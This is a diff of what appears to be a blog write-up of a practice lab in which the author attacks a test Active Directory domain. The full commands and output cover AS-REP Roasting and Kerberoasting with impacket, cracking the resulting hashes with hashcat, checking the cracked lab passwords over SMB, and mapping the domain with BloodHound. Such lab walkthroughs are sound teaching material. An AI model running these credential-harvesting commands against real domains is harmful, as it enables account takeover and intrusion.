@@ -10,11 +10,17 @@ tags:
 ---
 # Summary
 
-With the users we've enumerated, we can now begin attacking Active Directory. This post shows how I exploited a misconfiguration in Active Directory Kerberos Authentication that allows 
+With a list of valid users from Part 1, I could start attacking their accounts. This post shows how I abused two weaknesses in Active Directory's Kerberos authentication to pull crackable password hashes for domain accounts, then used a cracked account to dig deeper into the domain. **I recovered 4 hashes, cracked 3 of them, and used that access to map the domain with `BloodHound`, a tool that charts attack paths to high-value accounts.**
 
-# ASREP - Roasting
+To outline, in this post I:
+1. Harvest credential hashes with AS-REP Roasting and Kerberoasting
+2. Crack hashes and check what access they give
+3. Map the domain with `BloodHound` using a cracked account
+# AS-REP Roasting
 
-I start by blind-asrep roasting both domains with the user file we've created, and get a hit on brandon.stark
+AS-REP Roasting targets accounts that have Kerberos *pre-authentication* disabled. Normally, before the domain controller sends back any encrypted data, it makes you prove you know your password. If an account has that check turned off, anyone can request its login data and get back a hash to crack offline, no password needed.
+
+Because this attack only needs usernames, I ran it "blind" against both domains using the user list from Part 1:
 
 ```shell
 $ impacket-GetNPUsers north.sevenkingdoms.local/ -usersfile users.txt -format hashcat
@@ -29,7 +35,7 @@ $krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL:417f55b857fbb55feda0d0347f
 --snip--
 ```
 
-We can then crack the hash with hashcat
+I then cracked that hash with `hashcat`:
 
 ```bash
 $ hashcat -m 18200 asrep-hash /usr/share/wordlists/rockyou.txt 
@@ -44,9 +50,13 @@ Hash.Mode........: 18200 (Kerberos 5, etype 23, AS-REP)
 Hash.Target......: $krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOC...99743e
 ```
 
+Hash mode `18200` is hashcat's code for AS-REP hashes. It recovered `brandon.stark`'s password from the `rockyou` wordlist in seconds.
+
 # Kerberoasting
 
-Since we have a valid user:password, we can try kerberoasting
+Kerberoasting is the counterpart to AS-REP Roasting, with one key difference: it needs a valid account first. Any authenticated domain user can ask the DC for a service ticket for accounts that run a service (these have a "Service Principal Name," or SPN). The ticket comes back encrypted with the *service account's* password hash, which I can crack offline.
+
+Now that I had `brandon.stark`'s password, I used it to request every service ticket in the domain:
 
 ```bash
 $ impacket-GetUserSPNs -request -dc-ip 192.168.56.11 north.sevenkingdoms.local/brandon.stark:iseedeadpeople
@@ -58,38 +68,37 @@ $krb5tgs$23$*jon.snow$NORTH.SEVENKINGDOMS.LOCAL$north.se...$838b25f6377338665e36
 $krb5tgs$23$*sql_svc$NORTH.SEVENKINGDOMS.LOCAL$north.sev...$ba6ed50cd62d7a0c150c8ed7ce1fa3280909f3b406498cbfea4092b...
 ```
 
-Note that the hashes are all different, meaning they may be using a salt. 
+This returned hashes for three service accounts: `sansa.stark`, `jon.snow`, and `sql_svc`. (Note that `sansa.stark` wasn't vulnerable to AS-REP Roasting earlier but is kerberoastable here, since the two attacks rely on different conditions.)
 
-Cracking the passwords reveal the following
+Cracking those hashes revealed two more passwords:
 ```text
 jon.snow:iknownothing
 sansa.stark:345ertdfg
 ```
 
-`sql_svc` password is unknown.
+`sql_svc`'s password wasn't in my wordlist, so it stayed uncracked. Combined with `brandon.stark` from AS-REP Roasting, that's 4 hashes recovered and 3 cracked.
 
 # Checking for Access
 
-Now that we have some valid credentials I'll test for generic access to systems via smb, winrm and rdp using nxc
+With valid credentials I'll test for access to SMB to check the credentials actually work. 
 
 ```bash
 $ nxc smb 192.168.56.10 192.168.56.11 192.168.56.22 -u jon.snow -p iknownothing
 ```
 
 ```console
-SMB  192.168.56.11  445  WINTERFELL    [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL)
-SMB  192.168.56.22  445  CASTELBLACK   [*] Windows 10 / Server 2019 Build 17763 x64 (name:CASTELBLACK)
-SMB  192.168.56.10  445  KINGSLANDING  [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING)
+--snip--
 SMB  192.168.56.11  445  WINTERFELL    [+] north.sevenkingdoms.local\jon.snow:iknownothing
 SMB  192.168.56.22  445  CASTELBLACK   [+] north.sevenkingdoms.local\jon.snow:iknownothing
 SMB  192.168.56.10  445  KINGSLANDING  [-] sevenkingdoms.local\jon.snow:iknownothing STATUS_LOGON_FAILURE
+--snip--
 ```
 
-This confirms we have access to `north.sevenkingdoms.local` with the creds we've enumerated. 
+The output confirms SMB access to `north.sevenkindoms.local` with `jon.snow`. 
 
 # Valid credentials 
 
-Now that we have valid credentials, we can continue our enumeration of the `north.sevenkingdoms.local` domain. The simplest is to just run bloodhound for both domains
+With valid credentials in hand, I could enumerate the domain properly. `BloodHound` collects AD data, including users, groups, and who has permissions over what, and maps it into a graph that reveals attack paths. I ran the collector against both domains:
 
 ```bash
 $ bloodhound-python -d north.sevenkingdoms.local -u 'brandon.stark@north.sevenkingdoms.local' -p 'iseedeadpeople' -dc winterfell.north.sevenkingdoms.local -ns 192.168.56.11 -c all --zip
@@ -122,4 +131,10 @@ INFO: Done in 00M 02S
 INFO: Compressing output into 20261214172225_bloodhound.zip
 ```
 
-Now we can take the zip file outputted and put it into our GUI. We are looking for ACL and Delegation misconfigurations, but this will also give us an overview of the system as a whole. 
+The collector pulled 17 users, 51 groups, and the domain's trusts in about two seconds. I loaded the resulting zip into the BloodHound GUI to explore it.
+
+In the following labs, I will focus on two things:
+- **ACLs (Access Control Lists):** the permissions that say who can modify, reset, or take over another account or group. A low-privilege user with the right to reset an admin's password is a direct path up.
+- **Delegation:** a Kerberos feature that lets one account act on behalf of others. Misconfigured, it can let an attacker impersonate high-value users.
+
+Both are common ways to turn a cracked low-level account into domain-wide access, and the graph also gives a useful overview of the environment as a whole.
